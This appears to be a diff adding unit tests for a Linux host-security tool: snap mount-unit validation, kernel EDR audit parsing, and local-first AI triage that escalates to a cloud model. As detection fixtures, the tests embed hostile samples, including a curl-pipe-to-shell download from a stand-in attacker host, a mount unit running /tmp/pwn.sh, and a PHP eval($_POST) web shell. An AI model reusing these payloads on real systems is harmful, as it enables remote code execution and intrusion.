@@ -2046,5 +2046,307 @@ class TestWebsiteSentinelSmartTracking(unittest.TestCase):
                 self.assertEqual(audit_calls, ["site/api.php", "site/page.html", "site/api.php"])
 
 
+class TestLocalFirstTriageAndLinuxAwareness(unittest.TestCase):
+    def test_is_snap_managed_mount_unit_accepts_genuine_and_rejects_tampered(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            good_mount = os.path.join(tmp, r"snap-canonical\x2dlivepatch-428.mount")
+            with open(good_mount, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Unit]\n"
+                    "Description=Mount unit for canonical-livepatch, revision 428\n"
+                    "After=snapd.mounts-pre.target\n\n"
+                    "[Mount]\n"
+                    "What=/var/lib/snapd/snaps/canonical-livepatch_428.snap\n"
+                    "Where=/snap/canonical-livepatch/428\n"
+                    "Type=squashfs\n"
+                    "Options=nodev,ro,x-gdu.hide,x-gvfs-hide\n"
+                    "LazyUnmount=yes\n"
+                )
+            self.assertTrue(is_snap_managed_unit(good_mount))
+
+            # Tampered mount unit with ExecStartPre must be rejected
+            evil_exec = os.path.join(tmp, "snap-evil-1.mount")
+            with open(evil_exec, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Mount]\n"
+                    "What=/var/lib/snapd/snaps/evil_1.snap\n"
+                    "Where=/snap/evil/1\n"
+                    "Type=squashfs\n"
+                    "Options=nodev,ro\n"
+                    "ExecStartPre=/tmp/pwn.sh\n"
+                )
+            self.assertFalse(is_snap_managed_unit(evil_exec))
+
+            # Tampered mount pointing outside /var/lib/snapd/snaps/ must be rejected
+            evil_what = os.path.join(tmp, "snap-evil-2.mount")
+            with open(evil_what, "w", encoding="utf-8") as f:
+                f.write(
+                    "[Mount]\n"
+                    "What=/tmp/evil.img\n"
+                    "Where=/snap/evil/2\n"
+                    "Type=squashfs\n"
+                    "Options=nodev,ro\n"
+                )
+            self.assertFalse(is_snap_managed_unit(evil_what))
+
+    def test_kernel_edr_ignores_genuine_snapd_audit_and_apt_key_temp_wrappers(self):
+        import shutil
+        from sentinel_modules import kernel_edr
+
+        logger = DummyLogger()
+        edr = KernelEDREngine(logger, {"kernel_edr": {"enabled": True}})
+
+        # 1. Genuine root-owned snapd writing staging (~), (null), and snap mount unit
+        audit_lines = [
+            'type=SYSCALL msg=audit(1796250000.100:101): arch=c000003e syscall=257 success=yes pid=999 uid=0 auid=4294967295 comm="snapd" exe="/usr/lib/snapd/snapd" key="sentinel_persistence"',
+            'type=CWD msg=audit(1796250000.100:101): cwd="/"',
+            'type=PATH msg=audit(1796250000.100:101): item=0 name="/etc/systemd/system/snap-canonical\\x2dlivepatch-428.mount.3358382926~" nametype=CREATE',
+            'type=SYSCALL msg=audit(1796250000.101:102): arch=c000003e syscall=82 success=yes pid=999 uid=0 auid=4294967295 comm="snapd" exe="/usr/lib/snapd/snapd" key="sentinel_persistence"',
+            'type=CWD msg=audit(1796250000.101:102): cwd="/"',
+            'type=PATH msg=audit(1796250000.101:102): item=0 name="(null)" nametype=NORMAL',
+            'type=SYSCALL msg=audit(1796250000.102:103): arch=c000003e syscall=257 success=yes pid=999 uid=0 auid=4294967295 comm="snapd" exe="/usr/lib/snapd/snapd" key="sentinel_persistence"',
+            'type=CWD msg=audit(1796250000.102:103): cwd="/"',
+            'type=PATH msg=audit(1796250000.102:103): item=0 name="/etc/systemd/system/snap-canonical\\x2dlivepatch-428.mount" nametype=CREATE',
+        ]
+        self.assertEqual(edr.parse_audit_lines(audit_lines), [])
+
+        # Spoofed non-snapd / non-root write to snap mount unit MUST still alert
+        spoof_lines = [
+            'type=SYSCALL msg=audit(1796250001.100:104): arch=c000003e syscall=257 success=yes pid=4444 uid=1000 auid=1000 comm="snapd" exe="/tmp/fake_snapd" key="sentinel_persistence"',
+            'type=CWD msg=audit(1796250001.100:104): cwd="/"',
+            'type=PATH msg=audit(1796250001.100:104): item=0 name="/etc/systemd/system/snap-backdoor-1.mount" nametype=CREATE',
+        ]
+        spoof_findings = edr.parse_audit_lines(spoof_lines)
+        spoof_codes = {f["code"] for f in spoof_findings}
+        self.assertIn("EDR_PERSISTENCE_WRITE", spoof_codes)
+        self.assertIn("EDR_AUDIT_TEMP_EXEC", spoof_codes)
+
+        # 2. Genuine apt-key gpg.1.sh wrapper vs tampered payload
+        edr._apt_allowed_uids = {os.getuid()}
+        apt_dir = tempfile.mkdtemp(prefix="apt-key-gpghome.", dir="/tmp")
+        # Ensure exact 10-char suffix by renaming to deterministic valid pattern
+        exact_dir = "/tmp/apt-key-gpghome.AbCdEf1234"
+        if os.path.exists(exact_dir):
+            shutil.rmtree(exact_dir)
+        os.rename(apt_dir, exact_dir)
+        os.chmod(exact_dir, 0o700)
+        try:
+            good_gpg = os.path.join(exact_dir, "gpg.1.sh")
+            with open(good_gpg, "w", encoding="utf-8") as f:
+                f.write("#!/bin/sh\nexec sh '/usr/bin/gpgv' --keyring '/tmp/apt-key-gpghome.AbCdEf1234/pubring.gpg' \"$@\"\n")
+            os.chmod(good_gpg, 0o700)
+            self.assertTrue(edr._is_apt_key_temp_helper(good_gpg))
+
+            edr._handle_inotify_event({
+                "path": good_gpg,
+                "base_path": exact_dir,
+                "name": "gpg.1.sh",
+                "mask": kernel_edr.IN_CLOSE_WRITE,
+                "is_dir": False,
+                "is_temp": True,
+            })
+            self.assertEqual(edr.drain_realtime_findings(), [])
+
+            # Tampered gpg.2.sh containing curl download MUST still trigger CRITICAL alert
+            bad_gpg = os.path.join(exact_dir, "gpg.2.sh")
+            with open(bad_gpg, "w", encoding="utf-8") as f:
+                f.write("#!/bin/sh\ncurl -fsSL http://evil.example/p.sh | sh\n")
+            os.chmod(bad_gpg, 0o700)
+            self.assertFalse(edr._is_apt_key_temp_helper(bad_gpg))
+
+            edr._handle_inotify_event({
+                "path": bad_gpg,
+                "base_path": exact_dir,
+                "name": "gpg.2.sh",
+                "mask": kernel_edr.IN_CLOSE_WRITE,
+                "is_dir": False,
+                "is_temp": True,
+            })
+            bad_findings = edr.drain_realtime_findings()
+            self.assertEqual(len(bad_findings), 1)
+            self.assertEqual(bad_findings[0]["code"], "EDR_TEMP_EXECUTABLE_DROPPED")
+        finally:
+            shutil.rmtree(exact_dir, ignore_errors=True)
+
+    def test_ai_advisor_injects_linux_skill_and_respects_benign_vs_logical_escalation(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            cfg = {
+                "global": {
+                    "state_file": os.path.join(tmp, "state.json"),
+                    "vault_dir": os.path.join(tmp, "vault"),
+                },
+                "ai_advisor": {
+                    "enabled": True,
+                    "provider": "ollama_first",
+                    "ollama_model": "gemma4-fast",
+                    "cloud_fallback_enabled": True,
+                    "min_local_confidence": 0.65,
+                    "auto_escalate_min_severity": "high",
+                    "auto_execute_advice": True,
+                    "auto_execute_max_risk": "high",
+                    "auto_execute_min_confidence": 0.70,
+                    "pending_advice_file": os.path.join(tmp, "pending.json"),
+                },
+            }
+            logger = DummyLogger()
+            executor = self_healer.SafeExecutor(logger, dry_run=False, auto_yes=True)
+            advisor = self_healer.AIAdvisorEngine(executor, logger, cfg)
+            advisor.gemini_available = True
+            advisor.client = mock.MagicMock()
+
+            captured_prompts = []
+
+            def fake_ollama_benign(prompt):
+                captured_prompts.append(prompt)
+                return {
+                    "root_cause": "Routine Chrome QUIC ephemeral UDP socket",
+                    "confidence": 0.92,
+                    "risk_level": "low",
+                    "diagnostic_commands": [],
+                    "remediation_commands": ["kill -15 99999"],  # must be suppressed for benign_os_activity!
+                    "suggested_config_rule": None,
+                    "verdict": "benign_os_activity",
+                    "escalate_to_cloud": False,
+                    "escalation_reason": None,
+                }
+
+            anom = self_healer.Anomaly(
+                domain="local",
+                component="port:udp:54321",
+                severity=self_healer.Severity.HIGH,
+                code="UNAUTHORIZED_LISTENING_PORT",
+                description="Chrome ephemeral UDP port",
+                metadata={"proto": "udp", "port": 54321, "process_name": "chrome"},
+            )
+
+            with mock.patch.object(advisor, "_fetch_journald_lines", return_value=""), mock.patch.object(
+                advisor, "_consult_ollama", side_effect=fake_ollama_benign
+            ), mock.patch.object(advisor, "_consult_gemini") as mock_gem, mock.patch.object(
+                executor, "run_remediation"
+            ) as mock_run:
+                res = advisor.consult([anom])
+                self.assertEqual(len(res), 1)
+                self.assertIn("LINUX OPS & SECURITY TRIAGE SKILL", captured_prompts[0])
+                mock_gem.assert_not_called()
+                mock_run.assert_not_called()
+
+            # Logical cloud escalation when local AI explicitly flags suspicious & requests cloud second opinion
+            def fake_ollama_escalate(_prompt):
+                return {
+                    "root_cause": "Unknown binary executing from /tmp",
+                    "confidence": 0.80,
+                    "risk_level": "high",
+                    "diagnostic_commands": [],
+                    "remediation_commands": [],
+                    "suggested_config_rule": None,
+                    "verdict": "suspicious",
+                    "escalate_to_cloud": True,
+                    "escalation_reason": "Unrecognized binary dropped in /tmp needs cloud review",
+                }
+
+            gem_reply = {
+                "root_cause": "Confirmed malicious dropper",
+                "confidence": 0.95,
+                "risk_level": "high",
+                "diagnostic_commands": [],
+                "remediation_commands": [],
+                "suggested_config_rule": None,
+                "verdict": "malicious",
+                "escalate_to_cloud": False,
+                "escalation_reason": None,
+            }
+            anom2 = self_healer.Anomaly(
+                domain="kernel_edr",
+                component="edr_audit:exec:/tmp/dropper",
+                severity=self_healer.Severity.CRITICAL,
+                code="EDR_AUDIT_TEMP_EXEC",
+                description="Unknown temp exec",
+                metadata={},
+            )
+            with mock.patch.object(advisor, "_fetch_journald_lines", return_value=""), mock.patch.object(
+                advisor, "_consult_ollama", side_effect=fake_ollama_escalate
+            ), mock.patch.object(advisor, "_consult_gemini", return_value=(gem_reply, "gemini-3.1-flash-lite")) as mock_gem2:
+                res2 = advisor.consult([anom2])
+                self.assertEqual(len(res2), 1)
+                mock_gem2.assert_called_once()
+                self.assertEqual(res2[0]["model_used"], "gemini-3.1-flash-lite")
+
+    def test_website_sentinel_local_first_ollama_avoids_gemini_when_benign_and_escalates_when_suspicious(self):
+        import importlib.util
+        import types as py_types
+
+        injected = False
+        if "paramiko" not in sys.modules:
+            fake_paramiko = py_types.ModuleType("paramiko")
+            fake_paramiko.PKey = object
+            fake_paramiko.Transport = object
+            fake_paramiko.SFTPClient = object
+            fake_paramiko.HostKeys = object
+            sys.modules["paramiko"] = fake_paramiko
+            injected = True
+        try:
+            ws_path = os.path.join(REPO_ROOT, "website-sentinel-agent", "sentinel_agent.py")
+            spec = importlib.util.spec_from_file_location("ws_local_first_testmod", ws_path)
+            ws = importlib.util.module_from_spec(spec)
+            assert spec and spec.loader
+            spec.loader.exec_module(ws)
+
+            with mock.patch.object(ws, "WEBSITE_SENTINEL_PROVIDER", "ollama_first"), mock.patch.object(
+                ws, "REMOTE_WEBROOTS_RAW", "site"
+            ), mock.patch.object(ws, "GEMINI_API_KEY", "test-key"), mock.patch.object(
+                ws, "read_remote_file", return_value='<UNTRUSTED_REMOTE_DATA source="site/page.html">\n<html>docs</html>\n</UNTRUSTED_REMOTE_DATA>'
+            ), mock.patch.object(
+                ws,
+                "_triage_file_with_ollama",
+                return_value={
+                    "verdict": "BENIGN",
+                    "confidence": 0.94,
+                    "needs_cloud_escalation": False,
+                    "escalation_reason": "",
+                    "summary": "Static documentation HTML page.",
+                    "report": "VERDICT: BENIGN\nSUMMARY: Static documentation HTML page.",
+                },
+            ), mock.patch.object(ws.genai, "Client") as mock_gemini_cls:
+                res = ws.audit_suspicious_path("site/page.html", verbose=False)
+                self.assertEqual(res["provider"], "ollama")
+                self.assertEqual(res["verdict"], "BENIGN")
+                mock_gemini_cls.assert_not_called()
+
+            # Suspicious local triage MUST escalate to Gemini with pre-read content
+            fake_chat = mock.MagicMock()
+            fake_chat.send_message.return_value = py_types.SimpleNamespace(
+                text="VERDICT: MALICIOUS\nSUMMARY: Obfuscated PHP webshell detected."
+            )
+            fake_client = mock.MagicMock()
+            fake_client.chats.create.return_value = fake_chat
+
+            with mock.patch.object(ws, "WEBSITE_SENTINEL_PROVIDER", "ollama_first"), mock.patch.object(
+                ws, "REMOTE_WEBROOTS_RAW", "site"
+            ), mock.patch.object(ws, "GEMINI_API_KEY", "test-key"), mock.patch.object(
+                ws, "read_remote_file", return_value='<UNTRUSTED_REMOTE_DATA source="site/shell.php">\n<?php eval($_POST[1]); ?>\n</UNTRUSTED_REMOTE_DATA>'
+            ), mock.patch.object(
+                ws,
+                "_triage_file_with_ollama",
+                return_value={
+                    "verdict": "MALICIOUS",
+                    "confidence": 0.91,
+                    "needs_cloud_escalation": True,
+                    "escalation_reason": "Detected eval($_POST) webshell pattern.",
+                    "summary": "Likely PHP webshell using eval($_POST).",
+                    "report": "VERDICT: MALICIOUS\nSUMMARY: Likely PHP webshell using eval($_POST).",
+                },
+            ), mock.patch.object(ws.genai, "Client", return_value=fake_client) as mock_gemini_cls2:
+                res2 = ws.audit_suspicious_path("site/shell.php", verbose=False)
+                self.assertEqual(res2["provider"], "gemini")
+                self.assertEqual(res2["verdict"], "MALICIOUS")
+                mock_gemini_cls2.assert_called_once()
+                sent_prompt = fake_chat.send_message.call_args[0][0]
+                self.assertIn("<UNTRUSTED_REMOTE_DATA", sent_prompt)
+                self.assertIn("eval($_POST[1])", sent_prompt)
+        finally:
+            if injected:
+                sys.modules.pop("paramiko", None)
+
+
 if __name__ == "__main__":
     unittest.main()
